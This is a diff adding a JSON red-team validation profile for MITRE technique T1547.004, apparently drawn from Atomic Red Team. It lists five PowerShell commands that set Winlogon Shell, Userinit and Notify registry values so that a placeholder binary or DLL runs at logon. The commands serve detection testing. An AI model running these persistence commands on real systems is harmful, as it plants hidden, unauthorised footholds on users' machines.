@@ -1,0 +1,59 @@
+{
+  "profile_id": "profile_t1547_004",
+  "name": "T1547.004: Boot or Logon Autostart Execution: Winlogon Helper DLL",
+  "tactical_phase": "Persistence",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1547.004.",
+  "technique_ids": [
+    "T1547.004"
+  ],
+  "chain_sequence": [
+    1,
+    2,
+    3,
+    4,
+    5
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1547.004",
+      "technique_name": "Boot or Logon Autostart Execution: Winlogon Helper DLL",
+      "name": "Winlogon Shell Key Persistence - PowerShell",
+      "auto_generated_guid": "bf9f9d65-ee4d-4c3e-a843-777d04f19c38",
+      "executor": "powershell",
+      "command": "Set-ItemProperty \"HKCU:\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\\" \"Shell\" \"explorer.exe, #{binary_to_execute}\" -Force\n"
+    },
+    {
+      "technique_id": "T1547.004",
+      "technique_name": "Boot or Logon Autostart Execution: Winlogon Helper DLL",
+      "name": "Winlogon Userinit Key Persistence - PowerShell",
+      "auto_generated_guid": "fb32c935-ee2e-454b-8fa3-1c46b42e8dfb",
+      "executor": "powershell",
+      "command": "Set-ItemProperty \"HKCU:\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\\" \"Userinit\" \"Userinit.exe, #{binary_to_execute}\" -Force\n"
+    },
+    {
+      "technique_id": "T1547.004",
+      "technique_name": "Boot or Logon Autostart Execution: Winlogon Helper DLL",
+      "name": "Winlogon Notify Key Logon Persistence - PowerShell",
+      "auto_generated_guid": "d40da266-e073-4e5a-bb8b-2b385023e5f9",
+      "executor": "powershell",
+      "command": "New-Item \"HKCU:\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\Notify\\AtomicRedTeam\" -Force\nSet-ItemProperty \"HKCU:\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\Notify\\AtomicRedTeam\" \"DllName\" \"#{binary_to_execute}\" -Type ExpandString -Force\nSet-ItemProperty \"HKCU:\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\Notify\\AtomicRedTeam\" \"Logon\" \"#{function_to_execute}\" -Force\nSet-ItemProperty \"HKCU:\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\Notify\\AtomicRedTeam\" \"Impersonate\" 1 -Type DWord -Force\nSet-ItemProperty \"HKCU:\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\Notify\\AtomicRedTeam\" \"Asynchronous\" 0 -Type DWord -Force\n"
+    },
+    {
+      "technique_id": "T1547.004",
+      "technique_name": "Boot or Logon Autostart Execution: Winlogon Helper DLL",
+      "name": "Winlogon HKLM Shell Key Persistence - PowerShell",
+      "auto_generated_guid": "95a3c42f-8c88-4952-ad60-13b81d929a9d",
+      "executor": "powershell",
+      "command": "Set-ItemProperty \"HKLM:\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\\" \"Shell\" \"explorer.exe, #{binary_to_execute}\" -Force\n"
+    },
+    {
+      "technique_id": "T1547.004",
+      "technique_name": "Boot or Logon Autostart Execution: Winlogon Helper DLL",
+      "name": "Winlogon HKLM Userinit Key Persistence - PowerShell",
+      "auto_generated_guid": "f9b8daff-8fa7-4e6a-a1a7-7c14675a545b",
+      "executor": "powershell",
+      "command": "Set-ItemProperty \"HKLM:\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\\" \"Userinit\" \"Userinit.exe, #{binary_to_execute}\" -Force\n"
+    }
+  ]
+}
